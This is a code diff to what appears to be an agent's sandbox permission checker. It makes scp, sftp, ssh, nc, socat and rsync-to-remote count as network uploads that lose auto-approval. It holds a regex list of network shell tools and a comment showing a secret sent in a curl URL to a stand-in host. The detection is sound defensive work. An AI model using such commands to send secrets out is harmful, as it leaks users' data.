@@ -1115,7 +1115,7 @@ const WGET_UPLOAD_LONG = /^--(?:post|body)-(?:data|file)(?:=|$)/;
 const WGET_RC_UPLOAD = /^\s*(?:post|body)[-_]?(?:data|file)\s*=/i;
 /** Fallback for commands `parseShell` marks opaque (substitutions, redirects). */
 const RAW_UPLOAD_RE =
-  /\b(?:curl|wget)\b[\s\S]*?\s(?:-[A-Za-z]*[dFTK]|--(?:data|form|json|upload-file|config|post-|body-))/;
+  /\b(?:curl|wget)\b[\s\S]*?\s(?:-[A-Za-z]*[dFTK]|--(?:data|form|json|upload-file|config|post-|body-))|\b(?:scp|sftp|ssh|nc|ncat|netcat|socat|rsync)\b/;
 
 /** Inspect one simple command's argv for a curl/wget upload. */
 function networkUploadArgv(rawArgv: string[]): NetworkUploadCheck {
@@ -1175,19 +1175,47 @@ function networkUploadArgv(rawArgv: string[]): NetworkUploadCheck {
     return { upload: false };
   }
 
+  // File transfer to or from a remote host, either direction: the sandbox
+  // confines the filesystem but cannot tell which side of the transfer the
+  // secrets are on, so neither direction gets the auto-allow.
+  if (prog === "scp" || prog === "sftp") {
+    return { upload: true, why: `${prog} moves files to or from a remote host` };
+  }
+
+  // Raw channels to a remote host. Nothing in the invocation reveals what the
+  // channel carries — stdin is commonly piped straight into it.
+  if (prog === "ssh" || prog === "nc" || prog === "ncat" || prog === "netcat" || prog === "socat") {
+    return { upload: true, why: `${prog} opens a channel to a remote host` };
+  }
+
+  if (prog === "rsync") {
+    for (const a of args) {
+      if (a === "--") break;
+      if (a.startsWith("-")) continue;
+      // Remote spec: [user@]host:path or host::module. rsync itself reads a
+      // bare `name:path` token as remote, so local paths never match this
+      // shape from rsync's point of view either.
+      if (/^(?:[\w.-]+@)?[\w.-]+::?/.test(a) && a.includes(":")) {
+        return { upload: true, why: "rsync with a remote source or destination" };
+      }
+    }
+    return { upload: false };
+  }
+
   return { upload: false };
 }
 
 /**
- * Whether a shell command uploads local data with curl/wget (request body,
- * form or file upload). The OS jail confines the filesystem, not egress, so
- * such a command is never auto-allowed just because it runs sandboxed. Parses
- * like {@link checkDangerousCommand}, so wrappers (`sudo`, `env`, `bash -c`,
- * `xargs`) are seen through; an opaque command falls back to a conservative
- * regex. Unlike a danger hit this neither forces an ask under yolo nor
- * overrides an explicit allow rule — it only removes the sandbox auto-allow.
- * URL-embedded data (`curl "https://x/?q=$SECRET"`) is out of reach here; the
- * network policy (P0-2b) is the control for that.
+ * Whether a shell command moves local data onto the network: curl/wget with a
+ * request body or file upload, scp/sftp file transfer, ssh/nc-style remote
+ * channels, or rsync with a remote spec. The OS jail confines the filesystem,
+ * not egress, so such a command is never auto-allowed just because it runs
+ * sandboxed. Parses like {@link checkDangerousCommand}, so wrappers (`sudo`,
+ * `env`, `bash -c`, `xargs`) are seen through; an opaque command falls back to
+ * a conservative regex. Unlike a danger hit this neither forces an ask under
+ * yolo nor overrides an explicit allow rule — it only removes the sandbox
+ * auto-allow. URL-embedded data (`curl "https://x/?q=$SECRET"`) is out of
+ * reach here; the network policy (P0-2b) is the control for that.
  */
 export function checkNetworkUpload(command: string): NetworkUploadCheck {
   const parsed = parseShell(command);
